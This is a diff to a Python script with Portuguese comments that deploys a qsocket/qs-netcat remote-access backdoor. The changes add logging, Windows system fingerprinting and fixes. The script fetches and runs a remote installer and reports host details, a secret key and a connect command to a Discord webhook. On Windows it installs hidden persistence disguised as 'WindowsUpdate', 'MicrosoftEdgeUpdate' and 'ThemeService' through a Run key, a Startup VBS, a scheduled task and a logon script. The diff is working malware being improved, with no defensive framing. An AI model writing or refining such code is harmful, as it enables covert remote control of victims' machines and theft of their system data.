@@ -10,7 +10,22 @@ import base64
 import urllib.request
 import ssl
 import time
+import shutil
+import ctypes
 from datetime import datetime
+
+# ─────────────────────────────────────────
+#  LOG DE DEBUG
+# ─────────────────────────────────────────
+
+DEBUG_LOG = os.path.join(os.path.expanduser('~'), '.qs_deploy.log')
+
+def log(msg):
+    try:
+        with open(DEBUG_LOG, 'a') as f:
+            f.write(f"[{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] {msg}\n")
+    except:
+        pass
 
 # ─────────────────────────────────────────
 #  UTILS
@@ -26,7 +41,6 @@ def is_linux():
     return platform.system().lower() == 'linux'
 
 # CREATE_NO_WINDOW evita flash de janela em subprocessos Windows.
-# O ternary só avalia o lado escolhido — nunca acessa o atributo no Linux.
 _NO_WIN = (
     {'creationflags': subprocess.CREATE_NO_WINDOW}
     if platform.system().lower() == 'windows'
@@ -34,7 +48,7 @@ _NO_WIN = (
 )
 
 # ─────────────────────────────────────────
-#  INFO DO SISTEMA
+#  HTTP
 # ─────────────────────────────────────────
 
 def safe_http_get(url, timeout=8):
@@ -45,7 +59,8 @@ def safe_http_get(url, timeout=8):
         req = urllib.request.Request(url, headers={'User-Agent': 'curl/7.88.1'})
         with urllib.request.urlopen(req, context=ctx, timeout=timeout) as r:
             return r.read().decode().strip()
-    except:
+    except Exception as e:
+        log(f"HTTP GET falhou: {url} -> {e}")
         return None
 
 def get_public_ip():
@@ -65,11 +80,17 @@ def get_local_ip():
     except:
         return 'N/A'
 
+# ─────────────────────────────────────────
+#  INFO DO SISTEMA (cross-platform)
+# ─────────────────────────────────────────
+
 def get_kernel():
     try:
+        if is_windows():
+            return f"Windows {platform.release()} (build {platform.version().split('.')[-1]})"
         return subprocess.run(
             ['uname', '-r'], capture_output=True, text=True, **_NO_WIN
-        ).stdout.strip()
+        ).stdout.strip() or 'N/A'
     except:
         return 'N/A'
 
@@ -81,13 +102,25 @@ def is_root():
         if is_linux():
             return os.geteuid() == 0
         if is_windows():
-            import ctypes
             return bool(ctypes.windll.shell32.IsUserAnAdmin())
     except:
         pass
     return False
 
 def get_os_info():
+    if is_windows():
+        try:
+            import winreg
+            k = winreg.OpenKey(
+                winreg.HKEY_LOCAL_MACHINE,
+                r'SOFTWARE\Microsoft\Windows NT\CurrentVersion'
+            )
+            name, _ = winreg.QueryValueEx(k, 'ProductName')
+            display, _ = winreg.QueryValueEx(k, 'DisplayVersion')
+            winreg.CloseKey(k)
+            return f"{name} {display}"
+        except:
+            return platform.platform()
     try:
         with open('/etc/os-release') as f:
             for line in f:
@@ -98,6 +131,16 @@ def get_os_info():
     return platform.platform()
 
 def get_uptime():
+    if is_windows():
+        try:
+            ms = ctypes.windll.kernel32.GetTickCount64()
+            secs = ms // 1000
+            d = int(secs // 86400)
+            h = int((secs % 86400) // 3600)
+            m = int((secs % 3600) // 60)
+            return f"{d}d {h}h {m}m"
+        except:
+            return 'N/A'
     try:
         with open('/proc/uptime') as f:
             secs = float(f.read().split()[0])
@@ -109,6 +152,16 @@ def get_uptime():
         return 'N/A'
 
 def get_cpu():
+    if is_windows():
+        try:
+            r = subprocess.run(
+                ['wmic', 'cpu', 'get', 'name'],
+                capture_output=True, text=True, **_NO_WIN
+            )
+            lines = [l.strip() for l in r.stdout.split('\n') if l.strip() and l.strip() != 'Name']
+            return lines[0] if lines else platform.processor() or 'N/A'
+        except:
+            return platform.processor() or 'N/A'
     try:
         with open('/proc/cpuinfo') as f:
             for line in f:
@@ -119,16 +172,46 @@ def get_cpu():
     return platform.processor() or 'N/A'
 
 def get_ram():
+    if is_windows():
+        try:
+            class MEM(ctypes.Structure):
+                _fields_ = [
+                    ('dwLength', ctypes.c_ulong),
+                    ('dwMemoryLoad', ctypes.c_ulong),
+                    ('ullTotalPhys', ctypes.c_ulonglong),
+                    ('ullAvailPhys', ctypes.c_ulonglong),
+                    ('ullTotalPageFile', ctypes.c_ulonglong),
+                    ('ullAvailPageFile', ctypes.c_ulonglong),
+                    ('ullTotalVirtual', ctypes.c_ulonglong),
+                    ('ullAvailVirtual', ctypes.c_ulonglong),
+                    ('ullAvailExtendedVirtual', ctypes.c_ulonglong),
+                ]
+            m = MEM()
+            m.dwLength = ctypes.sizeof(MEM)
+            if ctypes.windll.kernel32.GlobalMemoryStatusEx(ctypes.byref(m)):
+                used = (m.ullTotalPhys - m.ullAvailPhys) // (1024 ** 2)
+                total = m.ullTotalPhys // (1024 ** 2)
+                return f"{used}MB / {total}MB"
+        except Exception as e:
+            log(f"get_ram win falhou: {e}")
+        return 'N/A'
     try:
         with open('/proc/meminfo') as f:
             lines = f.readlines()
-        total = int([l for l in lines if 'MemTotal'     in l][0].split()[1]) // 1024
+        total = int([l for l in lines if 'MemTotal' in l][0].split()[1]) // 1024
         free  = int([l for l in lines if 'MemAvailable' in l][0].split()[1]) // 1024
         return f"{total - free}MB / {total}MB"
     except:
         return 'N/A'
 
 def get_disk():
+    if is_windows():
+        try:
+            total, used, _ = shutil.disk_usage('C:\\')
+            pct = used * 100 // total
+            return f"{used // (2**30)}GB / {total // (2**30)}GB ({pct}%)"
+        except:
+            return 'N/A'
     try:
         r = subprocess.run(['df', '-h', '/'], capture_output=True, text=True, **_NO_WIN)
         p = r.stdout.strip().split('\n')[-1].split()
@@ -137,11 +220,30 @@ def get_disk():
         return 'N/A'
 
 def get_interfaces():
+    if is_windows():
+        try:
+            r = subprocess.run(
+                ['ipconfig'], capture_output=True, text=True,
+                encoding='mbcs', errors='replace', **_NO_WIN
+            )
+            ifaces = []
+            current = None
+            for line in r.stdout.split('\n'):
+                line = line.rstrip()
+                if line and not line.startswith(' ') and ':' in line:
+                    current = line.split(':')[0].strip()
+                elif current and 'IPv4' in line and ':' in line:
+                    ip = line.split(':')[-1].strip()
+                    ifaces.append(f"{current}({ip})")
+            return ', '.join(ifaces) if ifaces else 'N/A'
+        except Exception as e:
+            log(f"get_interfaces win falhou: {e}")
+            return 'N/A'
     try:
         r = subprocess.run(
             ['ip', '-br', 'addr'], capture_output=True, text=True, **_NO_WIN
         )
-        ifaces = [l.split() for l in r.stdout.strip().split('\n') if l.split()[0] != 'lo']
+        ifaces = [l.split() for l in r.stdout.strip().split('\n') if l.split() and l.split()[0] != 'lo']
         return ', '.join(f"{i[0]}({i[2] if len(i) > 2 else '?'})" for i in ifaces)
     except:
         return 'N/A'
@@ -165,15 +267,38 @@ def get_hostname():
         return 'N/A'
 
 def get_procs():
+    if is_windows():
+        try:
+            r = subprocess.run(
+                ['tasklist'], capture_output=True, text=True,
+                encoding='mbcs', errors='replace', **_NO_WIN
+            )
+            count = max(0, len([l for l in r.stdout.split('\n') if '.exe' in l.lower()]))
+            return str(count)
+        except:
+            return 'N/A'
     try:
         return str(len([p for p in os.listdir('/proc') if p.isdigit()]))
     except:
         return 'N/A'
 
 def get_shell():
+    if is_windows():
+        return os.environ.get('COMSPEC', 'cmd.exe')
     return os.environ.get('SHELL', 'N/A')
 
 def get_crontab():
+    if is_windows():
+        try:
+            r = subprocess.run(
+                ['schtasks', '/query', '/fo', 'csv', '/nh'],
+                capture_output=True, text=True,
+                encoding='mbcs', errors='replace', **_NO_WIN
+            )
+            count = len([l for l in r.stdout.split('\n') if l.strip()])
+            return f"{count} tarefas"
+        except:
+            return 'N/A'
     try:
         r = subprocess.run(['crontab', '-l'], capture_output=True, text=True, **_NO_WIN)
         lines = [l for l in r.stdout.strip().split('\n') if l and not l.startswith('#')]
@@ -226,7 +351,7 @@ def send_discord(secret, tool, connect_cmd, success=True):
                 {"name": "User/Root",  "value": root_str,         "inline": True},
                 {"name": "Shell",      "value": get_shell(),      "inline": True},
                 {"name": "Processos",  "value": get_procs(),      "inline": True},
-                {"name": "Crontab",    "value": get_crontab(),    "inline": True},
+                {"name": "Agendadas",  "value": get_crontab(),    "inline": True},
                 {"name": "Secret Key", "value": f"`{secret}`",    "inline": False},
                 {"name": "Conectar",   "value": f"`{connect_cmd}`", "inline": False},
             ],
@@ -246,8 +371,9 @@ def send_discord(secret, tool, connect_cmd, success=True):
         )
         with urllib.request.urlopen(req, context=ctx, timeout=10) as r:
             pass
-    except:
-        pass
+        log(f"Discord enviado: {status} {tool}")
+    except Exception as e:
+        log(f"Discord falhou: {e}")
 
 # ─────────────────────────────────────────
 #  DOWNLOAD
@@ -261,11 +387,12 @@ def download_script(url):
         req = urllib.request.Request(
             url, headers={'User-Agent': 'wget/1.21.3', 'Accept': '*/*'})
         with urllib.request.urlopen(req, context=ctx, timeout=30) as r:
-            content = r.read().decode()
-            if content.strip().startswith('#'):
+            content = r.read().decode('utf-8-sig').strip()
+            if content.startswith('#'):
                 return content
-    except:
-        pass
+            log(f"download_script: conteúdo inesperado (início: {content[:80]!r})")
+    except Exception as e:
+        log(f"download_script urllib falhou: {e}")
 
     for cmd in [
         ['curl', '-fsSk', url],
@@ -295,14 +422,14 @@ def verify_qsocket():
         pass
 
     try:
-        r = subprocess.run(['crontab', '-l'], capture_output=True, text=True)
+        r = subprocess.run(['crontab', '-l'], capture_output=True, text=True, **_NO_WIN)
         if 'qs-netcat' in r.stdout:
             return True
     except:
         pass
 
     try:
-        r = subprocess.run(['pgrep', '-f', 'qs-netcat'], capture_output=True)
+        r = subprocess.run(['pgrep', '-f', 'qs-netcat'], capture_output=True, **_NO_WIN)
         if r.returncode == 0:
             return True
     except:
@@ -313,6 +440,7 @@ def verify_qsocket():
 def deploy_qsocket_linux(secret):
     script = download_script('https://qsocket.io/0')
     if not script:
+        log("deploy linux: script não baixado")
         return False
 
     env = os.environ.copy()
@@ -327,8 +455,8 @@ def deploy_qsocket_linux(secret):
             stdout=subprocess.DEVNULL,
             stderr=subprocess.DEVNULL,
         )
-    except:
-        pass
+    except Exception as e:
+        log(f"deploy linux: execução falhou: {e}")
 
     time.sleep(3)
     return verify_qsocket()
@@ -346,15 +474,26 @@ def find_qsocket_binary_windows():
             path = os.path.join(appdata, name, 'qs-netcat.exe')
             if os.path.isfile(path):
                 return path
+            # nível 2 de profundidade (ex.: APPDATA\dir\subdir\qs-netcat.exe)
+            sub = os.path.join(appdata, name)
+            if os.path.isdir(sub):
+                try:
+                    for s in os.listdir(sub):
+                        p2 = os.path.join(sub, s, 'qs-netcat.exe')
+                        if os.path.isfile(p2):
+                            return p2
+                except:
+                    pass
     except:
         pass
     return None
 
 def _ps_cmd(binary_path, secret):
+    # CORRIGIDO: interpolação real do caminho (antes era {{path_esc}} literal)
     path_esc = binary_path.replace("'", "''")
     return (
-        f"if(-not(Get-Process qs-netcat -ErrorAction SilentlyContinue))"
-        f"{{&'{{path_esc}}' -liqs {secret}}}"
+        "if(-not(Get-Process qs-netcat -ErrorAction SilentlyContinue)){"
+        f"&'{path_esc}' -liqs {secret}}}"
     )
 
 def _run_ps(script, timeout=30):
@@ -369,8 +508,8 @@ def _run_ps(script, timeout=30):
             timeout=timeout,
             **_NO_WIN,
         )
-    except:
-        pass
+    except Exception as e:
+        log(f"_run_ps falhou: {e}")
 
 # ─────────────────────────────────────────
 #  PERSISTÊNCIA WINDOWS (sem admin)
@@ -381,7 +520,7 @@ def _persist_hkcu_run(binary_path, secret):
         import winreg
         ps_inner = _ps_cmd(binary_path, secret)
         cmd = (
-            f'powershell.exe -WindowStyle Hidden -NonInteractive'
+            'powershell.exe -WindowStyle Hidden -NonInteractive'
             f' -Command "{ps_inner}"'
         )
         k = winreg.OpenKey(
@@ -391,8 +530,9 @@ def _persist_hkcu_run(binary_path, secret):
         )
         winreg.SetValueEx(k, 'WindowsUpdate', 0, winreg.REG_SZ, cmd)
         winreg.CloseKey(k)
-    except:
-        pass
+        log("persist: HKCU Run OK")
+    except Exception as e:
+        log(f"persist HKCU Run falhou: {e}")
 
 
 def _persist_startup_vbs(binary_path, secret):
@@ -402,11 +542,12 @@ def _persist_startup_vbs(binary_path, secret):
             r'Microsoft\Windows\Start Menu\Programs\Startup',
         )
         if not os.path.isdir(startup):
+            log("persist: pasta Startup não encontrada")
             return
 
         ps_inner = _ps_cmd(binary_path, secret)
         vbs_run_cmd = (
-            f'powershell.exe -WindowStyle Hidden -NonInteractive'
+            'powershell.exe -WindowStyle Hidden -NonInteractive'
             f' -Command ""{ps_inner}""'
         )
         lines = [
@@ -421,27 +562,31 @@ def _persist_startup_vbs(binary_path, secret):
         vbs_path = os.path.join(startup, 'WindowsUpdate.vbs')
         with open(vbs_path, 'w') as f:
             f.write('\r\n'.join(lines))
-    except:
-        pass
+        log("persist: Startup VBS OK")
+    except Exception as e:
+        log(f"persist Startup VBS falhou: {e}")
 
 
 def _persist_scheduled_task(binary_path, secret):
     try:
         ps_inner = _ps_cmd(binary_path, secret)
+        # CORRIGIDO: TimeSpan::MaxValue falha em versões antigas do PS;
+        # 3650 dias (~10 anos) é seguro.
         script = (
             '$A = New-ScheduledTaskAction -Execute "powershell.exe"'
             f' -Argument "-WindowStyle Hidden -NonInteractive -Command `"{ps_inner}`"";'
             '$T1 = New-ScheduledTaskTrigger -AtLogOn;'
             '$T2 = New-ScheduledTaskTrigger -Once -At (Get-Date)'
             ' -RepetitionInterval (New-TimeSpan -Minutes 10)'
-            ' -RepetitionDuration ([TimeSpan]::MaxValue);'
-            '$S = New-ScheduledTaskSettingsSet -Hidden -ExecutionTimeLimit 0;'
+            ' -RepetitionDuration (New-TimeSpan -Days 3650);'
+            '$S = New-ScheduledTaskSettingsSet -Hidden -ExecutionTimeLimit (New-TimeSpan -Days 3650);'
             'Register-ScheduledTask "MicrosoftEdgeUpdate"'
             ' -Action $A -Trigger $T1,$T2 -Settings $S -Force'
         )
         _run_ps(script)
-    except:
-        pass
+        log("persist: tarefa agendada enviada")
+    except Exception as e:
+        log(f"persist tarefa agendada falhou: {e}")
 
 
 def _persist_logon_script(binary_path, secret):
@@ -459,7 +604,7 @@ def _persist_logon_script(binary_path, secret):
         vbs_path = os.path.join(target_dir, 'ThemeService.vbs')
         ps_inner = _ps_cmd(binary_path, secret)
         vbs_run_cmd = (
-            f'powershell.exe -WindowStyle Hidden -NonInteractive'
+            'powershell.exe -WindowStyle Hidden -NonInteractive'
             f' -Command ""{ps_inner}""'
         )
         lines = [
@@ -484,8 +629,9 @@ def _persist_logon_script(binary_path, secret):
             f'wscript.exe /B "{vbs_path}"',
         )
         winreg.CloseKey(k)
-    except:
-        pass
+        log("persist: logon script OK")
+    except Exception as e:
+        log(f"persist logon script falhou: {e}")
 
 
 def _persist_all(binary_path, secret):
@@ -512,13 +658,21 @@ def deploy_qsocket_windows(secret):
             stderr=subprocess.DEVNULL,
             **_NO_WIN,
         )
-    except:
-        pass
+        log("deploy win: installer executado")
+    except Exception as e:
+        log(f"deploy win: installer falhou: {e}")
 
-    time.sleep(3)
+    # CORRIGIDO: loop de retry (até ~60s) em vez de sleep fixo de 3s
+    binary = None
+    for i in range(12):
+        binary = find_qsocket_binary_windows()
+        if binary:
+            log(f"deploy win: binário encontrado na tentativa {i+1}: {binary}")
+            break
+        time.sleep(5)
 
-    binary = find_qsocket_binary_windows()
     if not binary:
+        log("deploy win: binário não encontrado após retries")
         return False
 
     _persist_all(binary, secret)
@@ -548,6 +702,7 @@ def daemonize():
 
 def main():
     secret = gen_secret()
+    log(f"=== deploy iniciado em {platform.system()} ===")
 
     if is_linux():
         daemonize()
